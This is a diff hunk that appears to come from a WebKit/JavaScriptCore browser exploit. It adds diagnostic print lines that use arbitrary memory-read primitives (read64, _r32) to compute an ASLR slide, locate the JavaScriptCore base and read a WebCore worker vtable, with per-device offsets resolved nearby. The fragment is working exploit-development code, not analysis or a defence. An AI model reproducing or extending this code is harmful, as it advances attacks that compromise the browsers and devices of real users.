@@ -9481,6 +9481,11 @@ let _namedCand = null;
           if (!offsets) { print('v76: RESOLVE FAIL no offsets'); throw new Error('device unresolved'); }
           /* verdict first, cheap fields only - no memory touched, nothing can kill it */
           print('v76: dev=' + device_model + ' slideA=' + _slideA.hex() + ' align=' + (_slideA & 0xfffn).toString(16) + ' magic=0x' + _r32(jsc_base).toString(16) + ' rows=' + _candRows.length);
+          print('v77: vt=0x' + offsets.WebCore__DedicatedWorkerGlobalScope_vtable.toString(16) + ' jsc=0x' + jsc_base.toString(16) + ' gfp=0x' + globalFuncParseFloat.toString(16) + ' dgfp=' + (globalFuncParseFloat - offsets.JavaScriptCore__globalFuncParseFloat).toString(16) + ' dtab=' + (jsc_base - offsets.jsc_base).toString(16));
+          try { print('v77: magicSld=0x' + _r32(jsc_base).toString(16)); } catch (e) { print('v77: magicSld ERR'); }
+          try { print('v77: magicNom=0x' + _r32(offsets.jsc_base).toString(16)); } catch (e) { print('v77: magicNom ERR'); }
+          try { print('v77: vtSld=0x' + _bare(read64(offsets.WebCore__DedicatedWorkerGlobalScope_vtable + _slideA)).toString(16)); } catch (e) { print('v77: vtSld ERR'); }
+          try { print('v77: vtNom=0x' + _bare(read64(offsets.WebCore__DedicatedWorkerGlobalScope_vtable)).toString(16)); } catch (e) { print('v77: vtNom ERR'); }
           let _gA = -1, _g0 = -1;
           try { _gA = _gateAt(_slideA, offsets); } catch (e) { print('v76: gateA THREW ' + (e && e.message)); }
           print('v76: gateA=' + _gA);
